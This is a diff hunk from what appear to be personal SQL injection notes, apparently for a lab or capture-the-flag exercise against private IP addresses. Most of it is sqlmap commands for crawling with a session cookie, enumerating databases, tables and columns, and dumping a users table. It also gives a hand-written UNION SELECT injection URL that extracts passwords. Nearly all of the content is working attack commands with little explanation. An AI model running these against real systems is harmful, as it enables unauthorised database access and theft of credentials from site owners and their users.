@@ -27,26 +27,6 @@ sqlmap -u 172.30.74.115/gigantic/login.php --forms --batch
 Options:
 burpsuite proxy (view http headers):   --proxy 'http://127.0.0.1'
 
-Crawling method, which allows the ability to add cookie.  Did not prove to be especially effective without id specified.
-sqlmap -u "http://172.30.70.98" --crawl=10 --level=3 --risk=2 --batch --forms --cookie=PHPSESSID=lff99ul72l7qpcnlnb8aj1bj86
-
-Find databases
-sqlmap -u "http://172.30.70.98/messageboard.php?id=1" --dbs
-
-Find all tables within the databases map
-sqlmap -u "http://172.30.68.73/messageboard.php?id=1" --tables -D information_schema 
-
-Find tables for specified database
-sqlmap -u "http://172.30.68.73/messageboard.php?id=1" --tables -D challenge
-
-Find all columns of tables within database
-sqlmap -u "http://172.30.68.73/messageboard.php?id=1" --columns -D challenge --dump
-
-Return records of specific table
-sqlmap -u "http://172.30.68.73/messageboard.php?id=1" --columns -T users --dump
-
-Or do it the manual way by typing in the URL:
-http://172.30.68.73/messageboard.php?id=1%20UNION%20SELECT%201,%20password%20,2,%203%20FROM%20users
 
 Crawling method, which allows the ability to add cookie.  Did not prove to be especially effective without id specified.
 sqlmap -u "http://172.30.70.98" --crawl=10 --level=3 --risk=2 --batch --forms --cookie=PHPSESSID=lff99ul72l7qpcnlnb8aj1bj86
